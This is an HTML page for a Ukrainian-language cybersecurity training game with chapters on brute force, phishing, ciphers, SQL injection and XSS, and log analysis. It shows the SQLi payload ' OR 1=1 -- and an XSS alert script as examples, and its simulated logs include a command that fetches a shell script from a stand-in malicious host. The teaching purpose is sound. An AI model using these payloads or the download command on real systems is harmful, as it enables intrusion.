@@ -1,0 +1,902 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="stylesheet" href="../reset.css">
+  <link rel="stylesheet" href="../utils/bootstrap-icons-1.13.1/bootstrap-icons-1.13.1/bootstrap-icons.css">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:ital,opsz,wght@0,14..32,100..900;1,14..32,100..900&family=JetBrains+Mono:ital,wght@0,100..800;1,100..800&family=Orbitron:wght@400..900&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="../utils/bootstrap-css/bootstrap.css">
+  <link rel="stylesheet" href="./account.css">
+  <link rel="icon" href="../images/logo.png" type="image/png">
+  <title>NullProtocol | Dashboard</title>
+</head>
+<body>
+    
+  <div class="sidebar-wrapper">
+      <div class="sidebar">
+        <h1>Null<span>Protocol</span></h1>
+        <div class="line"></div>
+        <div id="mySidenav" class="sidenav">
+          <a href="#" class="nav-item active" data-target="prestory-section">
+            <i class="bi bi-journal-richtext"></i>
+            предісторія
+          </a>
+          <a href="#" class="nav-item" data-target="dashboard-section">
+            <i class="bi bi-boxes"></i>
+            приладова панель
+          </a>
+          <a href="#" class="nav-item" data-target="characters-section">
+            <i class="bi bi-people"></i>
+            персонажі
+          </a>
+          <a href="#" class="nav-item" data-target="board-section">
+            <i class="bi bi-clipboard"></i>
+            дошка
+          </a>
+          <a href="#" class="nav-item" data-target="terminal-section">
+            <i class="bi bi-terminal"></i>
+            термінал
+          </a>
+          <a href="#" class="nav-item" data-target="progress-section">
+            <i class="bi bi-trophy"></i>
+            прогрес
+          </a>
+        </div>
+        <div class="agent-info">
+          <div class="agent-status">
+            активний агент
+          </div>
+          <div class="agent-name" id="agent-name">
+            GHOST_HUNTER_01
+          </div>
+          <div class="agent-progress">
+            <div class="agent-level">
+              lvl 5
+            </div>
+            <div class="agent-progress-bar-wrapper">
+              <div class="agent-progress-bar" style="width: 100%;" id="agent-progress-bar"></div>
+            </div>
+          </div>
+        </div>
+      </div>
+  </div>
+
+  <main class="main" id="account-main">
+
+    <div class="header-top">
+      <div class="header-top-left">
+        <span class="sys-text" id="sys-text">
+          <i class="bi bi-reception-4"></i>
+          SYS.NET_ACTIVE
+        </span>
+      </div>
+      <div class="header-top-right">
+        <span class="threat-level">
+          <i class="bi bi-exclamation-triangle"></i>
+          THREAT: ELEVATED
+        </span>
+        <span class="date" id="current-date"></span>
+        <span class="messages">
+          <i class="bi bi-bell"></i>
+        </span>
+      </div>
+    </div>
+
+    <section id="prestory-section" class="cyber-section active">
+      <div class="mission-wrapper">
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <h1>Архів: Операція "Null Protocol"</h1>
+            <p class="target-text">Класифікація: СУВОРО СЕКРЕТНО // РІВЕНЬ 5</p>
+          </div>
+        </div>
+      
+        <div class="mission-grid">
+          <div class="cyber-card prestory-card">
+            <div class="card-header">
+              <h3>ВИТОК ДАНИХ OMNICORP</h3>
+            </div>
+            <div class="intel-text">
+              <p>Все почалося з аномалії в мережі <strong>OmniCorp</strong>. 14 травня о 03:00 системні адміністратори помітили несанкціоноване копіювання зашифрованих архівів. Хтось не просто зламав систему — він знав її структуру зсередини.</p>
+            </div>
+          </div>
+        
+          <div class="cyber-card prestory-card highlight-border">
+            <div class="card-header">
+              <h3>ПОЯВА GHOST</h3>
+            </div>
+            <div class="intel-text">
+              <p>На місці зламу залишився цифровий підпис: <span class="code-accent">GHOST_PROT_V6</span>. Цей хакер став легендою Даркнету за одну ніч. Його ціль — викриття корпоративних секретів, що можуть змінити світовий порядок.</p>
+            </div>
+          </div>
+        
+          <div class="cyber-card prestory-card">
+            <div class="card-header">
+              <h3>ВАШЕ ЗАВДАННЯ</h3>
+            </div>
+            <div class="intel-text">
+              <p>Ви — провідний спеціаліст відділу "Null". Ваша мета: відстежити Ghost, використовуючи його ж методи, нейтралізувати загрозу та повернути дані, поки вони не стали публічними.</p>
+            </div>
+          </div>
+        </div>
+      
+        <div class="warning-box">
+            <small>УВАГА: БУДЬ-ЯКА СПРОБА КОПІЮВАННЯ ЦИХ ФАЙЛІВ ПРИЗВЕДЕ ДО БЛОКУВАННЯ ТЕРМІНАЛА.</small>
+        </div>
+      </div>
+    </section>
+
+    <section id="selection-screen" class="dashboard-section">
+      <div class="container">
+
+        <div class="section-header">
+          <h2>Панель системи</h2>
+          <div class="header-description">
+            огляд & звіт про стан
+          </div>
+        </div>
+      
+        <div class="agent-grid">
+
+          <div class="agent-stat cyber-card">
+            <div class="agent-stat-header">
+              <div class="agent-stat-left">
+                <div class="agent-icon-box">
+                  <i class="bi bi-shield"></i>
+                </div>
+                <div class="agent-info-hero">
+                  <div class="agent-call">operative</div>
+                  <div class="agent-hero-name">ghost_hunter_01</div>
+                  <div class="agent-rank">
+                    ранг: новачок // рівень 5
+                  </div>
+                </div>
+              </div>
+
+              <div class="agent-xp-info">
+                <div class="xp-value">1000</div>
+                <div class="xp-label">загальний XP</div>
+              </div>
+            </div>
+          
+            <div class="agent-progress-area">
+              <div class="progress-labels">
+                <span>Максимальний</span>
+                <span>100%</span>
+              </div>
+              <div class="agent-stat-bar-bg">
+                <div class="agent-stat-bar-fill" style="width: 100%;"></div>
+              </div>
+            </div>
+          </div>
+        
+          <div class="global-stats">
+            <h3 class="stats-title">
+              Global Stats
+              <div class="line"></div>
+            </h3>
+            
+            <div class="stat-row">
+              <span>розкритих випадків</span>
+              <span class="stat-value">0 / 6</span>
+            </div>
+            <div class="stat-row">
+              <span>досягнення</span>
+              <span class="stat-value">0</span>
+            </div>
+            <div class="stat-row threate">
+              <span>рівень загрози</span>
+              <span class="threat-badge">breached</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="cases-container">
+          <h2 class="cases-title">активні випадки</h2>
+        <div class="cases-wrapper">
+          <div class="case open" onclick="startLevel('Розділ 1: Перше порушення')" data-level-id="level-1">
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-shield"></i></div>
+              <div class="case-doneOrNot"><i class="bi bi-check-circle"></i></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 01</div>
+              <div class="case-name">Перше порушення</div>
+              <div class="case-description">Розслідуйте витік облікових даних OmniCorp.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Виконано</span></div>
+            </div>
+          </div>
+        
+          <div class="case open" onclick="startChapterTwo('Розділ 2: Фішингові атаки')" data-level-id="level-2">
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-bullseye"></i></div>
+              <div class="case-doneOrNot"><i class="bi bi-check-circle"></i></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 02</div>
+              <div class="case-name">Фішингова атака</div>
+              <div class="case-description">Проаналізуйте підозрілі вхідні листи.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Відкрито</span></div>
+            </div>
+          </div>
+        
+          <div class="case open" data-level-id="level-3" onclick="startChapterThree()">
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-terminal"></i></div>
+              <div class="case-doneOrNot"><i class="bi bi-check-circle"></i></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 03</div>
+              <div class="case-name">Приховане повідомлення</div>
+              <div class="case-description">Декодуйте перехоплені зашифровані тексти.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Відкрито</span></div>
+            </div>
+          </div>
+        
+          <div class="case open" data-level-id="level-4" onclick="startChapterFour('Розділ 4: Системні вразливості')"> 
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-exclamation-triangle"></i></div>
+              <div class="case-doneOrNot"></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 04</div>
+              <div class="case-name">Вразливість систем</div>
+              <div class="case-description">Знайдіть вектори атак SQLi та XSS.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Заблоковано</span></div>
+            </div>
+          </div>
+        
+          <div class="case open" data-level-id="level-5" onclick="startChapterFive('Розділ 5: Порушення роботи сервера')">
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-clock"></i></div>
+              <div class="case-doneOrNot"><i class="bi bi-lock"></i></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 05</div>
+              <div class="case-name">Злам сервера</div>
+              <div class="case-description">Перегляньте логи доступу до сервера.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Заблоковано</span></div>
+            </div>
+          </div>
+        
+          <div class="case locked" data-level-id="level-6" onclick="startChapterSix('Розділ 6: Протокол Ghost')">
+            <div class="case-header">
+              <div class="case-icon"><i class="bi bi-shield-slash"></i></div>
+              <div class="case-doneOrNot"><i class="bi bi-lock"></i></div>
+            </div>
+            <div class="case-content">
+              <div class="case-subtitle">Розділ 06</div>
+              <div class="case-name">Протокол Привид</div>
+              <div class="case-description">Фінальне протистояння з ворогом.</div>
+            </div>
+            <div class="line-case"></div>
+            <div class="case-footer">
+              <div class="case-status">Статус: <span>Заблоковано</span></div>
+            </div>
+          </div>
+        </div>
+        </div>
+    </section>
+
+    <section id="level-screen" style="display: none;">
+      <div class="mission-wrapper small">
+      
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <button onclick="backToMenu()" class="back-btn">← ПОВЕРНУТИСЯ</button>
+            <h1 id="current-level-title">РОЗДІЛ 1: ПЕРШИЙ ЗЛОМ</h1>
+            <p class="target-text">Ціль: Внутрішній портал OmniCorp</p>
+            <div class="level-1-desc"></div>
+          </div>
+        </div>
+      
+        <div class="mission-grid">
+        
+          <div class="mission-left">
+          
+            <div class="cyber-card">
+              <h3>БРИФІНГ МІСІЇ</h3>
+              <p>
+                OmniCorp зазнала витоку даних. Хакер "Ghost" отримав доступ,
+                використовуючи акаунт розробника зі слабким паролем.
+              </p>
+            
+              <ul class="objective-list">
+                <li class="done">Знайти портал OmniCorp</li>
+                <li class="active" id="startBruteForceLi">Запустити brute-force атаку</li>
+                <li id="aaa">Обійти авторизацію</li>
+              </ul>
+            </div>
+          
+            <div class="cyber-card">
+              <h3>>_ BRUTE FORCE TOOL</h3>
+              <div class="tool-display" id="toolDisplay">
+                READY...
+              </div>
+              <button class="run-btn" id="runBtn">
+                RUN HYDRA_CRACK.EXE
+              </button>
+            </div>
+          
+          </div>
+        
+          <div class="mission-right">
+            <div class="cyber-card access-card">
+            
+              <div class="omnicorp-logo">
+                <i class="bi bi-shield-lock"></i>
+                <span>OMNICORP</span>
+                <small>SECURE EMPLOYEE INTRANET</small>
+              </div>
+            
+              <div class="status-box" id="statusBox">
+                > ACCESS DENIED_
+              </div>
+            
+              <p class="welcome-msg" id="welcomeMsg"></p>
+              <p class="reward-text" id="rewardText"></p>
+            
+              <button class="next-btn" id="nextBtn" style="display:none;" onclick="startChapterTwo('Розділ 2: Фішингові атаки')">
+                PROCEED TO CHAPTER 2
+              </button>
+            
+            </div>
+          </div>
+        
+        </div>
+      </div>
+    </section>
+
+    <section id="level-2" style="display: none;">
+      <div class="mission-wrapper small">
+
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <h1 id="current-level-title-two">РОЗДІЛ 2: ФІШИНГОВА АТАКА</h1>
+            <p class="target-text">Аналіз вхідних повідомлень</p>
+          </div>
+          <button onclick="backToMenu()" class="back-btn">← ПОВЕРНУТИСЯ</button>
+        </div>
+      
+        <div class="mission-grid">
+          <div class="mission-left">
+            <div class="cyber-card">
+              <h3>THREAT INTEL</h3>
+              <p class="intel-text">Проаналізуйте листи на ознаки соціальної інженерії.</p>
+
+              <div class="score-display-box">
+                <small>SCORE</small>
+                <div id="current-score">0 / 10</div>
+              </div>
+            
+              <div class="status-complete-msg" id="chapter-complete-text" style="display: none; color: #818181;">
+                <i class="bi bi-check-all"></i> УРОК ЗАВЕРШЕНО
+              </div>
+            
+              <button class="run-btn" id="proceedBtn" disabled style="margin-top: 20px;" onclick="startChapterThree()">
+                PROCEED TO CH.3
+              </button>
+            </div>
+          </div>
+        
+          <div class="mission-right">
+            <div class="cyber-card email-card">
+
+              <div class="email-header-top">
+                <i class="bi bi-envelope"></i>
+                <span id="email-counter">Message 1 of 4</span>
+              </div>
+            
+              <div class="email-display-area">
+                <div id="explanation-overlay" class="explanation-overlay">
+                  <div class="overlay-content">
+                    <h2 id="result-title">ПРАВИЛЬНО</h2>
+                    <p id="explanation-text">Тут буде текст пояснення...</p>
+                    <button onclick="nextEmail()" class="next-level-btn">ПРОДОВЖИТИ</button>
+                  </div>
+                </div>
+              
+                <div id="email-dynamic-content" class="email-body" style="color: #818181; "></div>
+              </div>
+            
+              <div class="choice-container" id="choice-controls">
+                <button class="choice-btn legit-btn" onclick="checkAnswer(true)">
+                  <i class="bi bi-shield-check"></i> ЛЕГІТИМНИЙ
+                </button>
+                <button class="choice-btn phish-btn" onclick="checkAnswer(false)">
+                  <i class="bi bi-shield-exclamation"></i> ФІШИНГ
+                </button>
+              </div>
+            
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="level-3" style="display: none;">
+      <div class="mission-wrapper small">
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <h1 id="current-level-title-three">Розділ 3: Приховане послання</h1>
+            <p class="target-text">Перехоплена передача-привид</p>
+          </div>
+          <button onclick="backToMenu()" class="back-btn">← ПОВЕРНУТИСЯ</button>
+        </div>
+      
+        <div class="mission-grid">
+          <div class="mission-left">
+            <div class="cyber-card">
+              <h3>МЕТА МІСІЇ</h3>
+              <p class="intel-text">Ми перехопили два фрагменти коду. Твоє завдання: розшифрувати їх і ввести отримані значення в термінал перевірки.</p>
+
+              <div class="intercepted-box">
+                <small>FRAGMENT_A (CAESAR)</small>
+                <div class="cipher-preview">KLSWX_TVSXSGSP_MRMXMEXIH_QIIX_EX_RSHI_7</div>
+              </div>
+            
+              <div class="intercepted-box">
+                <small>FRAGMENT_B (BASE64, використовуйте CyberChef)</small>
+                <div class="cipher-preview">eW91X29uX3RoZV9yaWdodF93YXlfR0hPU1Q=</div>
+              </div>
+            
+              <div id="ctf-status" class="status-complete-msg" style="display: none; color: #00ff41; margin-top: 15px;">
+                <i class="bi bi-shield-check"></i> ACCESS GRANTED
+              </div>
+
+              <button class="run-btn" id="proceedBtn3" disabled onclick="saveLevelProgress('level-3'); backToMenu();" style="margin-top: 20px;">
+                FINISH CHAPTER 3
+              </button>
+            </div>
+          </div>
+        
+          <div class="mission-right">
+            <div class="cyber-card tool-card">
+              <div class="tool-header"><i class="bi bi-terminal"></i> ВСТАВТЕ СЮЛИ ФЛАГИ</div>
+
+              <div class="input-group">
+                <label>DECODED FRAGMENT Alabel>
+                <input type="text" id="ans-caesar" placeholder="Введіть результат Цезаря..." class="cipher-input" autocomplete="off">
+              </div>
+            
+              <div class="input-group">
+                <label>DECODED FRAGMENT B</label>
+                <input type="text" id="ans-base64" placeholder="Введіть результат Base64..." class="cipher-input" autocomplete="off">
+              </div>
+            
+              <button class="run-btn" id="verify-ctf" style="width: 100%; background: rgba(0, 243, 255, 0.1);">
+                VERIFY CODES
+              </button>
+            </div>
+          
+            <div class="cyber-card tool-card" style="margin-top: 20px;">
+              <div class="tool-header"><i class="bi bi-key"></i> CAESAR TOOL (SHIFT TESTER)</div>
+              <input type="range" id="ctf-slider" min="0" max="10" value="0" class="cyber-slider">
+              <div id="ctf-tool-out" class="output-box" style="font-size: 0.8rem;">KLSWX_TVSXSGP</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="level-4" class="cyber-section">
+      <div class="mission-wrapper">
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <h1 id="current-level-title-four">Розділ 4: Системні вразливості</h1>
+            <p class="target-text">Ідентифікація експлуатації: SQLi & XSS</p>
+            <div class="level-4-desc"></div>
+          </div>
+          <button onclick="backToMenu()" class="back-btn">← ПОВЕРНУТИСЯ</button>
+        </div>
+      
+        <div class="mission-grid">
+          <div class="cyber-card">
+            <div class="card-header">
+              <h3>SQL-ІН'ЄКЦІЯ</h3>
+            </div>
+            <p class="intel-text">
+              Ghost використав SQLi, щоб обійти авторизацію. Спробуйте повторити це, використовуючи тавтологію <code class="code-accent">' OR 1=1 --</code>.
+            </p>
+          
+            <div class="input-group">
+              <label>ІМ'Я КОРИСТУВАЧА</label>
+              <input type="text" id="sql-user" placeholder="admin" autocomplete="off">
+            </div>
+          
+            <div class="input-group">
+              <label>ПАРОЛЬ</label>
+              <input type="password" id="sql-pass" placeholder="password">
+            </div>
+          
+            <div class="query-box">
+              <small>ЗГЕНЕРОВАНИЙ SQL ЗАПИТ</small>
+              <div id="sql-query-display">SELECT * FROM users WHERE user = '' AND pass = ''</div>
+            </div>
+          
+            <div id="sql-status" class="success-msg" style="display: none;">
+              <i class="bi bi-unlock"></i> BYPASS SUCCESSFUL
+            </div>
+          </div>
+        
+          <div class="cyber-card">
+            <div class="card-header">
+              <h3>ВРАЗЛИВІСТЬ XSS</h3>
+            </div>
+            <p class="intel-text">
+              Введіть скрипт (напр. <code class="code-accent">&lt;script&gt;alert(1)&lt;/script&gt;</code>), щоб побачити різницю в рендерингу.
+            </p>
+          
+            <div class="input-group">
+              <label>INPUT PAYLOAD</label>
+              <input type="text" id="xss-input-field" placeholder="<script>...">
+            </div>
+          
+            <div class="render-split">
+              <div class="render-box">
+                <label class="label-safe">БЕЗПЕЧНИЙ (ESCAPED)</label>
+                <div id="render-safe" class="display-area"></div>
+              </div>
+
+              <div class="render-box">
+                <label class="label-danger">ВРАЗЛИВИЙ (UNESCAPED)</label>
+                <div id="render-vuln" class="display-area vuln-border"></div>
+              </div>
+            </div>
+          </div>
+        </div>
+      
+        <div class="action-footer">
+          <button class="finish-btn" id="proceedBtn4" disabled onclick="saveLevelProgress('level-4'); backToMenu();">
+            ЗАВЕРШИТИ РОЗДІЛ 4
+          </button>
+        </div>
+      </div>
+    </section>
+
+    <section id="level-5" class="cyber-section">
+        <div class="mission-wrapper">
+            <div class="mission-top-bar">
+                <div class="mission-title-area">
+                    <h1 id="current-level-title-five">Розділ 5: Server Breach</h1>
+                    <p class="target-text">Реагування на інциденти та аналіз журналів</p>
+                    <div class="level-5-desc"></div>
+                </div>
+              <button onclick="backToMenu()" class="back-btn">← ПОВЕРНУТИСЯ</button>
+            </div>
+          
+            <div class="mission-grid">
+                <div class="cyber-card log-card">
+                    <div class="card-header">
+                        <h3>SYSTEM ACCESS LOGS</h3>
+                        <div class="log-filters">
+                            <button class="filter-btn active">ALL</button>
+                            <button class="filter-btn">INFO</button>
+                            <button class="filter-btn">HIGH</button>
+                            <button class="filter-btn">CRITICAL</button>
+                        </div>
+                    </div>
+
+                    <div class="logs-container" id="logs-list">
+                        <div class="log-entry" onclick="inspectLog(this, 0)">
+                            <div class="log-meta"><span>23:01:45</span> <span>IP: 192.168.1.105</span> <span class="tag-info">INFO</span></div>
+                            <div class="log-content"><span class="cmd">[USER_LOGIN]</span> dev_admin</div>
+                        </div>
+                        <div class="log-entry" onclick="inspectLog(this, 1)">
+                            <div class="log-meta"><span>23:02:12</span> <span>IP: 192.168.1.105</span> <span class="tag-info">INFO</span></div>
+                            <div class="log-content"><span class="cmd">[FILE_READ]</span> /var/www/config.php</div>
+                        </div>
+                        <div class="log-entry high-alert" onclick="inspectLog(this, 2)">
+                            <div class="log-meta"><span>23:05:33</span> <span>IP: 10.0.0.52</span> <span class="tag-high">HIGH</span></div>
+                            <div class="log-content"><span class="cmd">[DB_QUERY]</span> SELECT * FROM users WHERE username='admin' --</div>
+                        </div>
+                        <div class="log-entry crit-alert" onclick="inspectLog(this, 3)">
+                            <div class="log-meta"><span>23:05:35</span> <span>IP: 10.0.0.52</span> <span class="tag-crit">CRITICAL</span></div>
+                            <div class="log-content"><span class="cmd">[DB_QUERY]</span> SELECT * FROM users WHERE username='admin' OR 1=1 --</div>
+                        </div>
+                        <div class="log-entry crit-alert" onclick="inspectLog(this, 4)">
+                            <div class="log-meta"><span>23:05:36</span> <span>IP: 10.0.0.52</span> <span class="tag-crit">CRITICAL</span></div>
+                            <div class="log-content"><span class="cmd">[USER_LOGIN]</span> admin (BYPASS)</div>
+                        </div>
+                        <div class="log-entry crit-alert" onclick="inspectLog(this, 5)">
+                            <div class="log-meta"><span>23:06:10</span> <span>IP: 10.0.0.52</span> <span class="tag-crit">CRITICAL</span></div>
+                            <div class="log-content"><span class="cmd">[SYSTEM_CMD]</span> wget http://malicious.io/shell.sh</div>
+                        </div>
+                    </div>
+                </div>
+              
+                <div class="cyber-card inspector-card">
+                    <div class="card-header">
+                        <h3>LOG INSPECTOR</h3>
+                    </div>
+
+                    <div id="inspector-content">
+                        <div class="empty-inspector">ВИБЕРІТЬ ЗАПИС ДЛЯ АНАЛІЗУ</div>
+                    </div>
+                  
+                    <div class="inspector-actions">
+                        <button id="flag-patient-zero" class="finish-btn" disabled>FLAG AS PATIENT ZERO</button>
+                        <p id="hint-text" class="hint-msg"></p>
+                    </div>
+                </div>
+            </div>
+          
+            <div class="action-footer">
+                <button class="finish-btn" id="proceedBtn5" disabled onclick="saveLevelProgress('level-5'); backToMenu();">
+                    ЗАВЕРШИТИ РОЗДІЛ 5
+                </button>
+            </div>
+        </div>
+    </section>
+
+    <section id="level-6" class="cyber-section">
+      <div class="mission-wrapper">
+        <div class="mission-top-bar">
+          <div class="mission-title-area">
+            <h1 id="current-level-title-six">Chapter 6: Ghost Protocol</h1>
+            <p class="target-text">Final Confrontation</p>
+          </div>
+          <button onclick="backToMenu()" class="back-btn">← BACK TO DASH</button>
+        </div>
+      
+        <div class="mission-grid">
+          <div class="cyber-card">
+            <div class="card-header">
+              <span class="icon">👻</span>
+              <h3>DIRECT LINK ESTABLISHED</h3>
+            </div>
+            <div class="terminal-chat-window">
+              <div id="ghost-chat-box" class="chat-content"></div>
+            </div>  
+            <div id="player-action-area" class="response-zone">
+              <div id="dialogue-options"></div>
+            </div>
+          </div>
+        
+          <div class="cyber-card">
+            <div class="card-header">
+              <span class="icon">🛰️</span>
+              <h3>TARGET TRACKING</h3>
+            </div>
+            <div class="radar-container">
+              <div class="radar">
+                <div class="radar-sweep"></div>
+                <div class="target-dot" style="display:none;"></div>
+              </div>
+              <div class="tracking-stats">
+                <p>TRACING CONNECTION...</p>
+                <p>IP: <span class="code-accent">145.22.89.11</span></p>
+                <p>LOC: <span id="loc-status">UNKNOWN</span></p>
+              </div>
+            </div>
+
+            <div id="final-stats" class="completion-area" style="display: none;">
+              <h3 class="success-msg">INVESTIGATION COMPLETE</h3>
+              <button class="finish-btn" onclick="saveLevelProgress('level-6'); backToMenu();">
+                VIEW FINAL PROGRESS
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="characters-section" id="characters-section">
+      <div class="container characters-container">
+        <div class="section-header">
+          <h2 class="cases-title">Досьє персонажів</h2>
+          <div class="header-description">зацікавлені особи</div>
+        </div>
+        
+        <div class="section-main">
+          <div class="characters-wrapper">
+            
+            <div class="character player-card">
+              <div class="corner top-left"></div><div class="corner top-right"></div>
+              <div class="corner bottom-left"></div><div class="corner bottom-right"></div>
+              
+              <div class="character-photo player-img">
+                <img src="../images/u-photo.jpg" alt="You photo" style="width: 100%;">
+                <div class="photo-overlay">YOU</div>
+              </div>
+              <div class="character-content">
+                <div class="character-call">Слідчий</div>
+                <div class="character-name">GHOST_HUNTER_01</div>
+                <div class="character-info">
+                  <div class="info-row">
+                    <span>СТАТУС</span>
+                    <span class="status-active">АКТИВНИЙ</span>
+                  </div>
+                  <div class="info-row">
+                    <span>РІВЕНЬ</span>
+                    <span>4</span>
+                  </div>
+                  <div class="info-row">
+                    <span>ДОСВІД (XP)</span>
+                    <span>555</span>
+                  </div>
+                </div>
+              </div>
+            </div>
+          
+            <div class="character target-card ghost-red">
+              <div class="corner top-left"></div><div class="corner top-right"></div>
+              <div class="corner bottom-left"></div><div class="corner bottom-right"></div>
+              
+              <div class="character-photo ghost-img">
+                <img src="../images/ghost-photo.webp" alt="Hacker photo" style="width: 100%;">
+                <div class="photo-label">НА ВОЛІ</div>
+              </div>
+              <div class="character-content">
+                <div class="character-call">Невідомий хакер</div>
+                <div class="character-name">GHOST</div>
+                <div class="character-description">
+                  Висококваліфікований зловмисник, що спеціалізується на багатовекторних атаках. Особа невідома. Мотиви незрозумілі.
+                </div>
+                <div class="character-footer">
+                  <div class="suspicion-wrapper">
+                    <div class="suspicion-header"><span>ШКАЛА ПІДОЗРИ</span> <span>100%</span></div>
+                    <div class="progress-bar"><div class="progress red" style="width: 100%"></div></div>
+                  </div>
+                  <div class="evidence-row">
+                    <span>ФАЙЛИ ДОКАЗІВ</span>
+                    <span>14</span>
+                  </div>
+                </div>
+              </div>
+            </div>
+          
+            <div class="character target-card">
+              <div class="corner top-left"></div><div class="corner top-right"></div>
+              <div class="corner bottom-left"></div><div class="corner bottom-right"></div>
+              
+              <div class="character-photo ceo-img">
+                <img src="../images/ceo-photo.jpg" alt="Ceo photo" style="width: 100%;">
+                <div class="photo-label">СКОМПРОМЕТОВАНИЙ</div>
+              </div>
+              <div class="character-content">
+                <div class="character-call">Жертва / Основна ціль</div>
+                <div class="character-name">ГЕНЕРАЛЬНИЙ ДИРЕКТОР</div>
+                <div class="character-description">
+                  Керівник OmniCorp. Його обліковий запис було зламано через фішинг, що призвело до початкового витоку даних.
+                </div>
+                <div class="character-footer">
+                  <div class="suspicion-wrapper">
+                    <div class="suspicion-header"><span>ШКАЛА ПІДОЗРИ</span> <span>40%</span></div>
+                    <div class="progress-bar"><div class="progress green" style="width: 40%"></div></div>
+                  </div>
+                  <div class="evidence-row">
+                    <span>ФАЙЛИ ДОКАЗІВ</span>
+                    <span>3</span>
+                  </div>
+                </div>
+              </div>
+            </div>
+          
+            <div class="character target-card">
+              <div class="corner top-left"></div><div class="corner top-right"></div>
+              <div class="corner bottom-left"></div><div class="corner bottom-right"></div>
+              
+              <div class="character-photo agent-img">
+                <img src="../images/agent-Vince.jpg" alt="Agent Vince photo" style="width: 100%;">
+                <div class="photo-label">АКТИВНИЙ</div>
+              </div>
+              <div class="character-content">
+                <div class="character-call">Відділ кіберзлочинів</div>
+                <div class="character-name">АГЕНТ ВЕНС</div>
+                <div class="character-description">
+                  Провідний детектив відділу кіберзлочинів. Координує міжвідомчу відповідь на атаки Ghost.
+                </div>
+                <div class="character-footer">
+                  <div class="suspicion-wrapper">
+                    <div class="suspicion-header"><span>ШКАЛА ПІДОЗРИ</span> <span>10%</span></div>
+                    <div class="progress-bar"><div class="progress green" style="width: 10%"></div></div>
+                  </div>
+                  <div class="evidence-row">
+                    <span>ФАЙЛИ ДОКАЗІВ</span>
+                    <span>0</span>
+                  </div>
+                </div>
+              </div>
+            </div>
+          
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="board-section" id="board-section">
+      <div class="container board-container">
+        <div class="section-header">
+          <h2>Дошка розслідування</h2>
+          <div class="header-description">мережа кореляції доказів</div>
+        </div>
+      
+        <div class="board-canvas">
+          <svg class="connections-svg">
+            <line x1="40%" y1="20%" x2="55%" y2="40%" stroke="#00ff7f" stroke-width="2" />
+            <line x1="55%" y1="40%" x2="40%" y2="65%" stroke="#00ff7f" stroke-width="2" />
+            <line x1="40%" y1="65%" x2="50%" y2="85%" stroke="#00ff7f" stroke-width="2" />
+          </svg>
+        
+          <div class="node suspect ghost" style="top: 10%; left: 35%;">
+            <i class="fas fa-user"></i>
+            <span>Ghost (Unknown)</span>
+          </div>
+        
+          <div class="node file" style="top: 35%; left: 50%;">
+            <i class="fas fa-file-alt"></i>
+            <span>merger_details.pdf</span>
+          </div>
+        
+          <div class="node incident" style="top: 55%; left: 35%;">
+            <i class="fas fa-shield-alt"></i>
+            <span>OmniCorp Breach</span>
+          </div>
+        
+          <div class="node ip" style="top: 55%; left: 55%;">
+            <i class="fas fa-network-wired"></i>
+            <span>145.22.89.11</span>
+          </div>
+        
+          <div class="node suspect admin" style="top: 80%; left: 45%;">
+            <i class="fas fa-user-secret"></i>
+            <span>dev_admin</span>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="terminal-section" id="terminal-section">
+      <div class="container container-terminal">
+        <div class="section-header">
+          <h2>Безпечний термінал</h2>
+          <div class="header-description">інтерфейс командного рядка</div>
+        </div>
+      
+        <div class="terminal-window">
+          <div class="terminal-header">
+            <span class="prompt-user">root@omnicorp-internal:~</span>
+          </div>
+          <div class="terminal-body" id="terminalOutput">
+            <div class="output-line">OmniCorp Secure Terminal v9.0.4</div>
+            <div class="output-line">Type 'help' for a list of available commands.</div>
+          </div>
+          <div class="terminal-input-line">
+            <span class="prompt-char">$</span>
+            <input type="text" id="terminalInput" autofocus spellcheck="false">
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="cyber-section" id="progress-section">
+      <div class="container progress-container">
+          <h2>404 Not Found</h2>
+          <p>в розробці</p>
+      </div>
+    </section>
+  </main>
+
+
+  <script src="./account.js"></script>
+</body>
+</html>
